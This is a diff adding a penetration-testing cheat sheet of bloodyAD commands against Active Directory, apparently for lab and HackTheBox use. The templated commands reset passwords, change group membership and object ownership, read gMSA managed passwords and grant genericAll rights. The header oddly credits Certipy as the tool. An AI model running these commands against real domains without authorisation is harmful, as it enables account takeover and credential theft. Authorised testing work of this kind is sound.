@@ -1,0 +1,25 @@
+% bloodyAD, Active Directory enumeration and attack tool
+; Source: https://github.com/wind010/navi-cheats
+; Tool: https://github.com/ly4k/Certipy
+
+# Change the password of a target_username in Active Directory
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> set password <target_username> '<new_password>' 
+
+# Add target_username to target_group in Active Directory
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> add groupMember <target_group> <target_username>
+
+# Set the owner of target_object to target_username in Active Directory
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> set owner <target_object> <target_username>
+
+# Search for Group Managed Service Accounts (gMSA) in Active Directory and display their sAMAccountName and msDS-ManagedPassword attributes
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> get search --filter '(objectClass=msDS-GroupManagedServiceAccount)' --attr sAMAccountName,msDS-ManagedPassword 
+
+# Remove ACCOUNTDISABLE flag from target_username in Active Directory to enable the account (re-enable account)
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> remove uac <target_username> -f ACCOUNTDISABLE
+
+# Add genericAll rights to target_username for a specified OU in Active Directory
+bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> add genericAll <target_organizational_unit> <target_username>    
+; OU=FOREST MIGRATION,OU=DCHERCULES,DC=HERCULES,DC=HTB
+
+# List all writable objects in Active Directory with detailed information
+ bloodyAD --host <target_ip> -d <domain_name> -u <username> -p <password> get writable --detail
